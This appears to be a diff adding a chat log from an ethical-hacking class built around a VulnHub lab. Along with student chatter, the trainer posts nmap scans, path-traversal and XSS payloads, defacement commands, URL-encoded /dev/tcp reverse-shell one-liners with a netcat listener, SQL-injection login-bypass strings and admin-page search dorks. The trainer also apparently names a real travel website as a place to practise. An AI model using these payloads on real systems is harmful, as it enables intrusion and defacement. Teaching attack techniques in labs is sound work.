@@ -1,0 +1,60 @@
+00:15:03	Mohammed Misbahuddin:	GOOD EVENING
+00:18:28	Raghuveer Reddy:	Can you please repeat again
+00:18:40	sai karthik sastry guggilla:	yes sir i am late
+00:20:23	sai karthik sastry guggilla:	done sir
+00:23:02	HS Trainer:	http://burp
+00:27:54	sai karthik sastry guggilla:	1
+00:27:56	Mohammed Misbahuddin:	1
+00:35:32	Mohammed Misbahuddin:	bangalore
+00:42:08	Mohammed Misbahuddin:	80 rupess
+00:47:33	HS Trainer:	Web Parameter Tampering | OWASP Foundation
+00:49:34	subhani shaik:	Do we have any sites like this?
+00:50:16	subhani shaik:	Okay sir
+00:54:51	HS Trainer:	svrtravels.com
+00:59:34	sai karthik sastry guggilla:	1
+00:59:47	sai karthik sastry guggilla:	donedone
+00:59:55	HS Trainer:	Replying to "done
+done"
+
+k
+01:02:43	HS Trainer:	Command Injection | OWASP Foundation
+01:04:43	HS Trainer:	wallaby
+01:05:08	HS Trainer:	Wallaby's: Nightmare (v1.0.2) ~ VulnHub
+01:09:03	sai karthik sastry guggilla:	going on
+01:14:46	sai karthik sastry guggilla:	1
+01:15:28	Raghuveer Reddy:	2 mins more please
+01:15:51	HS Trainer:	Replying to "2 mins more please"
+
+sure
+01:19:18	HS Trainer:	rarlabs.com
+01:28:27	HS Trainer:	route -n
+01:30:39	sai karthik sastry guggilla:	sr i am getting two such ip with gmbh
+01:30:59	sai karthik sastry guggilla:	no
+01:32:39	HS Trainer:	sudo nmap -sS -T4 targetip
+01:32:46	sai karthik sastry guggilla:	got it sir
+01:34:51	HS Trainer:	http://targetip open in kali firefox browser
+01:37:20	HS Trainer:	sudo nmap -O -T4 targetip
+01:38:34	HS Trainer:	targetip/?page=../etc/passwd
+01:40:20	HS Trainer:	targetip/?page=<script>alert("1")</script>
+01:40:39	Mohammed Misbahuddin:	Dude, MIsbah what are you trying over here?!
+01:41:15	sai karthik sastry guggilla:	1
+01:42:54	HS Trainer:	sudo nmap -sS -T4 targetip
+01:44:25	HS Trainer:	sudo nmap -sS -T4 -p- targetip
+01:46:01	HS Trainer:	http://targetip:60080
+01:48:20	HS Trainer:	http://targetip:60080/?page=home
+01:50:10	HS Trainer:	http://targetip:60080/?page=
+01:50:27	HS Trainer:	dirb http://targetip:60080/?page=
+01:54:33	sai karthik sastry guggilla:	sir try mailer
+01:55:01	sai karthik sastry guggilla:	coming soon guys
+01:59:39	HS Trainer:	http://targetip:60080/?page=mailer&mail=mail
+02:02:58	HS Trainer:	echo '<h1>YOU ARE HACKED BY GODZILLA</h1>' > hacked.html
+02:04:43	HS Trainer:	echo '<script>alert("hacked")</script>' > 404.html
+02:07:43	sai karthik sastry guggilla:	sir break?
+02:07:55	sai karthik sastry guggilla:	k sir
+02:08:59	HS Trainer:	targetip:60080/?page=mailer&mail=
+02:19:36	HS Trainer:	bash -c "bash -i >& /dev/tcp/attackerip/attackerport 0>&1"bash -c "bash -i >& /dev/tcp/192.168.0.236/53 0>&1"bash -c "bash -i >%26 %2fdev%2ftcp%2fattackerip%2fattackerport 0>%261"open terminal and type predefinedly:sudo nc -lvp attackerport
+02:21:28	HS Trainer:	break for 10 minutes
+02:21:29	sai karthik sastry guggilla:	break
+02:36:13	HS Trainer:	SQL Injection | OWASP Foundation
+02:37:35	HS Trainer:	Types of SQL Injection:1. authentication bypass attack2. error and union sql injection3. blind and time based sql injection
+02:43:37	HS Trainer:	Authentication bypass attack:==================================1' or '1'='1a' or 's'='sa' or '1'='1' or '1'='1admin'(--inurl:adminlogin.phpinurl:admin-login.phpinurl:admin_login.phpinurl:admin/login.php
